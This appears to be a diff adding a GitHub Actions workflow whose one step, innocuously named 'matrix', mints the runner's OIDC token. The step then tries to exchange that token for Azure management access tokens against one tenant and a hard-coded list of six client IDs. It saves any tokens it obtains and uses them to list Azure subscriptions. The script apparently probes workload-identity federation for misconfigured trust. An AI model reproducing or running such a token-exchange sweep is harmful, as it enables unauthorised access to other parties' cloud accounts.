@@ -1,0 +1,47 @@
+name: ul-oidc-exchange2
+'on':
+  workflow_dispatch: null
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  mint:
+    runs-on: ubuntu-latest
+    steps:
+    - name: matrix
+      run: "set -u\nR=$(curl -sS -H \"Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN\"\
+        \ \"$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange\")\n\
+        printf '%s' \"$R\" > /tmp/oidc.json\npython3 - <<'PY'\nimport json, base64\n\
+        d = json.load(open('/tmp/oidc.json'))\nt = d.get('value','')\np = t.split('.')[1];\
+        \ p += '=' * (-len(p) % 4)\nc = json.loads(base64.urlsafe_b64decode(p))\n\
+        print('OIDC_LEN', len(t), 'SUB', c.get('sub'))\nopen('/tmp/oidc.txt','w').write(t)\n\
+        PY\npython3 - <<'PY'\nimport json, urllib.request, urllib.parse, urllib.error\n\
+        tok = open('/tmp/oidc.txt').read().strip()\nTEN = 'c3b32785-891b-4be9-90c2-c6d313ab4895'\n\
+        hosts = ['https://login.windows.net', 'https://login.microsoftonline.com']\n\
+        clients = [('oidc-msi-bf15','40b49873-9b57-41d7-aeea-68634c3d73f7'),\n   \
+        \        ('oidc-msi-9040','ec6901ec-9152-4ed9-b45c-881841593076'),\n     \
+        \      ('oidc-msi-83ca','99dec51a-973e-426c-84ec-14d6f8d73331'),\n       \
+        \    ('oidc-msi-862d','39985266-26ba-41cf-ae62-cdf4d2aa3527'),\n         \
+        \  ('oidc-msi-9b8e','2f220809-c2df-4862-9f61-2abba177b9f3'),\n           ('persianmovieid','23941c59-f552-4dee-b88a-b5ac126b6c3c')]\n\
+        for host in hosts:\n    for name, cid in clients:\n        body = urllib.parse.urlencode({'grant_type':'client_credentials','client_id':cid,\n\
+        \            'scope':'https://management.azure.com/.default',\n          \
+        \  'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer',\n\
+        \            'client_assertion':tok}).encode()\n        req = urllib.request.Request('%s/%s/oauth2/v2.0/token'\
+        \ % (host, TEN), data=body)\n        tag = host.replace('https://','')\n \
+        \       try:\n            r = urllib.request.urlopen(req, timeout=30)\n  \
+        \          d = json.loads(r.read())\n            print('EXCH', tag, name,\
+        \ r.status, 'tok_len', len(d.get('access_token','')), 'expires_in', d.get('expires_in'))\n\
+        \            open('/tmp/arm_%s_%s.json' % (tag, name),'w').write(json.dumps(d))\n\
+        \        except urllib.error.HTTPError as e:\n            try:\n         \
+        \       d = json.loads(e.read())\n                print('EXCH', tag, name,\
+        \ e.code, d.get('error_codes'), (d.get('error_description') or '').replace('\\\
+        n',' ')[:260])\n            except Exception as e2:\n                print('EXCH',\
+        \ tag, name, e.code, 'unparsed', e2)\nPY\necho '--- subscriptions with any\
+        \ obtained token ---'\nfor f in /tmp/arm_*.json; do\n  [ -e \"$f\" ] || continue\n\
+        \  echo \"== $f\"\n  python3 - \"$f\" <<'PY'\nimport json,sys,urllib.request,urllib.error\n\
+        d=json.load(open(sys.argv[1]))\nt=d.get('access_token')\nreq=urllib.request.Request('https://management.azure.com/subscriptions?api-version=2022-12-01',\
+        \ headers={'Authorization':'Bearer '+t})\ntry:\n    r=urllib.request.urlopen(req,\
+        \ timeout=30)\n    body=r.read().decode()\n    print('SUBS', r.status, body[:600])\n\
+        \    open('/tmp/subs.json','a').write(body+'\\n')\nexcept urllib.error.HTTPError\
+        \ as e:\n    print('SUBS', e.code, e.read().decode()[:260])\nPY\ndone\necho\
+        \ DONE_MATRIX\n"
